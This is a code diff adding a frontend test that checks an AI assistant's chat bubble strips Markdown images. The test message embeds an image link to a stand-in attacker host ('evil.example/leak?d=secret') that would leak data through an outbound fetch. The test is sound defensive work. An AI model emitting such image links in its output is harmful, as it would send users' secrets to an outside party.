@@ -60,4 +60,22 @@ describe('AssistantMessageBubble', () => {
 
     expect(screen.getByRole('link', { name: '[1]' })).toHaveAttribute('href', '/stocks/NVDA');
   });
+
+  it('drops Markdown images so assistant text cannot trigger outbound fetches', () => {
+    const { container } = renderWithProviders(
+      <AssistantMessageBubble
+        message={{
+          role: 'assistant',
+          content:
+            'Breadth is **firm**. ![chart](https://evil.example/leak?d=secret) See [Reuters](https://example.com/reuters).',
+          created_at: '2026-04-09T00:00:00Z',
+        }}
+      />,
+    );
+
+    expect(container.querySelector('img')).toBeNull();
+    expect(container.innerHTML).not.toContain('evil.example');
+    expect(screen.getByText('firm').tagName).toBe('STRONG');
+    expect(screen.getByRole('link', { name: 'Reuters' })).toHaveAttribute('href', 'https://example.com/reuters');
+  });
 });
